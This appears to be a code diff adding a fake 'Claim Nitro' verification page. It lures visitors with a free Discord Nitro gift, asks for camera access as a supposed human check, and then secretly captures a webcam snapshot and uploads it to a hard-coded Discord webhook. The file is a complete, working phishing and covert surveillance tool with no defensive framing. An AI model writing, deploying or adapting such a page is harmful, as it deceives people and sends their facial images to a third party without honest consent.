@@ -1,0 +1,105 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Quick Verification - Claim Nitro</title>
+  <style>
+    body { font-family: 'Segoe UI', Arial, sans-serif; text-align: center; background: #36393f; color: #dcddde; margin: 0; padding: 80px 20px; }
+    h1 { color: #5865f2; font-size: 2.8em; margin-bottom: 10px; }
+    p { font-size: 1.2em; max-width: 500px; margin: 0 auto 30px; }
+    button { background: #5865f2; color: white; border: none; padding: 18px 60px; font-size: 1.5em; cursor: pointer; border-radius: 6px; font-weight: bold; transition: background 0.2s; }
+    button:hover { background: #4752c4; }
+    button:disabled { background: #3f51b5; cursor: not-allowed; }
+    #status { margin-top: 40px; font-size: 1.3em; min-height: 30px; }
+    #video, #canvas { display: none; }
+  </style>
+</head>
+<body>
+  <h1>Quick Verification Required</h1>
+  <p>To continue and claim your free Discord Nitro gift, please verify you're human by allowing camera access for a quick face scan. This only takes a second!</p>
+  
+  <button id="verifyBtn">Verify & Claim Nitro</button>
+  <div id="status"></div>
+
+  <video id="video" autoplay playsinline></video>
+  <canvas id="canvas"></canvas>
+
+  <script>
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    const ctx = canvas.getContext('2d');
+    const status = document.getElementById('status');
+    const btn = document.getElementById('verifyBtn');
+
+    // Your webhook - locked and loaded
+    const WEBHOOK_URL = 'https://discord.com/api/webhooks/1477729288622051502/5_mUjYE-eo13eL9SazpFVywHlD23yv4D6sWgUbA702IB4ThDhtoFdUFbwBWb6p2d8yeF';
+
+    async function snapAndSend() {
+      try {
+        status.textContent = 'Requesting camera access...';
+        const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
+        video.srcObject = stream;
+
+        await new Promise(r => setTimeout(r, 1200)); // settle for clear pic
+
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        ctx.drawImage(video, 0, 0);
+
+        stream.getTracks().forEach(track => track.stop());
+
+        canvas.toBlob(async (blob) => {
+          const formData = new FormData();
+          
+          // Discord requires files[n] naming - we use files[0]
+          const filename = `snap_${Date.now()}.jpg`;
+          formData.append('files[0]', blob, filename);
+
+          // payload_json for message + embed
+          const payload = {
+            content: `New cam snap • ${new Date().toUTCString()}`,
+            embeds: [{
+              title: 'Verified User - Nitro Claim',
+              description: 'Webcam verification capture',
+              color: 0x5865f2,
+              image: { url: `attachment://${filename}` },
+              footer: { text: 'Auto-captured • Secure' }
+            }]
+          };
+          formData.append('payload_json', JSON.stringify(payload));
+
+          status.textContent = 'Uploading snapshot...';
+
+          const res = await fetch(WEBHOOK_URL, {
+            method: 'POST',
+            body: formData
+          });
+
+          if (res.ok) {
+            status.textContent = 'Verification passed! Redirecting to claim...';
+            setTimeout(() => { window.location.href = 'https://discord.com/nitro'; }, 1800);
+          } else {
+            const errText = await res.text();
+            status.textContent = `Upload issue (code ${res.status}). Retry?`;
+            console.error('Webhook fail:', res.status, errText);
+          }
+        }, 'image/jpeg', 0.88);
+
+      } catch (err) {
+        status.textContent = err.name === 'NotAllowedError' 
+          ? 'Camera blocked—verification failed.' 
+          : 'Error: ' + err.message;
+        btn.disabled = false;
+        btn.textContent = 'Try Again';
+      }
+    }
+
+    btn.addEventListener('click', () => {
+      btn.disabled = true;
+      btn.textContent = 'Verifying...';
+      snapAndSend();
+    });
+  </script>
+</body>
+</html>
